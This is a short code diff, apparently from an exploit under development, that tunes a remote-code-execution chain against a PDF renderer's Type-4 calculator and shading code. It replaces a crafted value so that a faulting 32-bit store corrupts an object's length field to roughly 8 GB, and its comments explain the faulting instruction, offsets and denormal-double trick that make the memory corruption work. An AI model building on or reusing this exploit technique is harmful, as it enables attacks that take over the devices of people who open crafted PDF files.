@@ -505,9 +505,15 @@ NSString *ModShading5RCE(void) {
         return @"112611 RCE: d1._bytes offset not found";
     }
 
-    // the value: a CFIndex whose BITS are 0x0000000100000000 - a denormal
-    // double, so the Type-4 calculator builds it exactly (write_pdf4).
-    uint64_t m = 0x0000000100000000ULL;
+    // The value: a CFIndex whose BITS the Type-4 calculator builds exactly
+    // (<m> 2 -1074 exp mul lands on the denormal whose bits are m).
+    // The faulting store is a 32-bit STR (0xb9000edf = str w31,[x22,#0xc]), so
+    // only the LOW 32 bits of each output reach memory.  0x0000000100000000 has
+    // zero low bits - that is why the victim's length came back 0 instead of
+    // huge.  0x00000001FFFFFFFF puts 0xFFFFFFFF in the low half and 1 in the
+    // high half, so the 8-byte _length at d0+0x10 becomes
+    // 0x00000001FFFFFFFF (~8 GB) - far past the 0x1000 the chain checks for.
+    uint64_t m = 0x00000001FFFFFFFFULL;
     struct { int rows, vpr, nout; } geo[] = {
         { 2, 64, 2816 }, { 256, 136, 256 }, { 2, 64, 256 },
         { 256, 64, 256 }, { 64, 136, 1024 }, { 8, 136, 2816 },
